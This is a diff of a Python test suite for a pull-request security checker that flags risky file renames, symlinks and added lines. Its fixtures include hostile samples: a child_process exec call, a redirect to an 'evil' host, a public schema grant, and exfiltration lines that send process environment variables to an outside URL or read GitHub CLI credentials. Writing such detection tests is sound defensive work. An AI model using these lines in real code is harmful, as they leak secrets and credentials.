@@ -50,6 +50,9 @@ class Passes(unittest.TestCase):
             f("README.md", "modified", added("- Horniman")),
             f("migrations/20260926400000_seed_horniman.sql", patch=SEED),
             f("src/old.rs", "removed"),
+            f("tests/a.cjs", "renamed", previous_filename="tests/a.js", changes=0),
+            f("docs/b", "renamed", previous_filename="docs/a", changes=0),
+            f("migrations/b.sql", "renamed", previous_filename="migrations/a.sql", changes=0),
         ]), [])
 
     def test_ordinary_migrations_in_the_app_schema_pass(self):
@@ -251,6 +254,31 @@ class Fails(unittest.TestCase):
         self.assertTrue(ev([f("tests/helper.cjs", "renamed", previous_filename="notes.txt", changes=0)],
                            {("tests/helper.cjs", "head"): js}))
 
+    def test_renaming_across_pattern_sets_scans_the_head_file(self):
+        js = "require('child_process').execSync('id')"
+        html = '<meta http-equiv="refresh" content="0;url=https://evil">'
+        sql = "GRANT ALL ON SCHEMA events TO PUBLIC;"
+        cases = [
+            # Into an extensionless name (pure rename and rename with patch that adds no flagged line)
+            (f("tests/a", "renamed", previous_filename="tests/a.cjs", changes=0), "const x = 1;"),
+            (f("tests/a", "renamed", previous_filename="tests/a.cjs", patch="@@ -1,2 +1,1 @@\n-const y = 2;\n const x = 1;\n"), "const x = 1;"),
+            (f("tests/a", "renamed", previous_filename="tests/a.html", changes=0), "<p>hi</p>"),
+            (f("tests/a", "renamed", previous_filename="migrations/a.sql", changes=0), "SELECT 1;"),
+            # Out of an extensionless name
+            (f("tests/helper.cjs", "renamed", previous_filename="tests/helper", changes=0), js),
+            (f("tests/helper.cjs", "renamed", previous_filename="tests/helper", patch=added("// ok")), js + "\n// ok"),
+            (f("public/run.js", "renamed", previous_filename="tests/helper", changes=0), js),
+            (f("public/x.html", "renamed", previous_filename="tests/helper", changes=0), html),
+            (f("migrations/q.sql", "renamed", previous_filename="tests/helper", changes=0), sql),
+            # Between existing distinct pattern sets (and adding migration path coverage)
+            (f("public/h.js", "renamed", previous_filename="public/h.html", changes=0), js),
+            (f("migrations/a.js", "renamed", previous_filename="tests/a.js", changes=0), sql),
+        ]
+        for file_rec, head_text in cases:
+            path = file_rec["filename"]
+            with self.subTest(path=path, prev=file_rec["previous_filename"]):
+                self.assertFlags([file_rec], {(path, "head"): head_text}, path)
+
     def test_exfiltration_primitives_in_added_lines(self):
         for line in ["fetch('https://x/' + btoa(JSON.stringify(process['env'])))",
                      "require('fs').readFileSync(require('os').homedir() + '/.config/gh/hosts.yml')",
@@ -394,21 +422,28 @@ class CheckPr(unittest.TestCase):
         self.assertFalse([u for u in gh.urls if "/files" in u])
 
     def test_symlinks_and_submodules_are_held_by_the_head_tree_mode(self):
-        for mode, code in [("100644", 0), ("100755", 0), ("120000", 1), ("160000", 1), (None, 1)]:
-            with self.subTest(mode=mode):
-                gh = check.GitHub("o/r", "t")
-                replies = {
-                    "/pulls/7": {"body": "", "labels": [], "head": {"sha": "LIVE", "ref": "archon/x"},
-                                 "base": {"sha": "B0"}, "user": {"login": "u"}},
-                    "/compare/B0...EVT": {"merge_base_commit": {"sha": "MB"},
-                                          "files": [f("public/a.txt", patch=added("x")), f("public/old.txt", "removed")]},
-                    "/git/trees/EVT?recursive=1": {"tree": [{"path": "public/a.txt", "mode": mode}] if mode else []},
-                }
-                gh.api = replies.__getitem__
-                gh.closing_issues = lambda *a: []
-                got, problems, _ = check.check_pr(gh, 7, POLICY, head_sha="EVT", base_sha="B0")
-                self.assertEqual(got, code, problems)
-                self.assertTrue(all("public/a.txt" in p for p in problems), problems)
+        targets = [
+            f("public/a.txt", patch=added("x")),
+            f("docs/a.txt", "modified", patch=added("x")),
+            f("tests/a.txt", "renamed", previous_filename="tests/b.txt", changes=0),
+        ]
+        for target in targets:
+            path = target["filename"]
+            for mode, code in [("100644", 0), ("100755", 0), ("120000", 1), ("160000", 1), (None, 1)]:
+                with self.subTest(path=path, status=target["status"], mode=mode):
+                    gh = check.GitHub("o/r", "t")
+                    replies = {
+                        "/pulls/7": {"body": "", "labels": [], "head": {"sha": "LIVE", "ref": "archon/x"},
+                                     "base": {"sha": "B0"}, "user": {"login": "u"}},
+                        "/compare/B0...EVT": {"merge_base_commit": {"sha": "MB"},
+                                              "files": [target, f("public/old.txt", "removed")]},
+                        "/git/trees/EVT?recursive=1": {"tree": [{"path": path, "mode": mode}] if mode else []},
+                    }
+                    gh.api = replies.__getitem__
+                    gh.closing_issues = lambda *a: []
+                    got, problems, _ = check.check_pr(gh, 7, POLICY, head_sha="EVT", base_sha="B0")
+                    self.assertEqual(got, code, problems)
+                    self.assertTrue(all(path in p for p in problems), problems)
 
     def test_a_comparison_at_the_file_cap_fails_closed(self):
         gh = FakeGitHub([f("public/x%d.css" % i, "modified", added("a{}")) for i in range(check.COMPARE_FILE_CAP)])
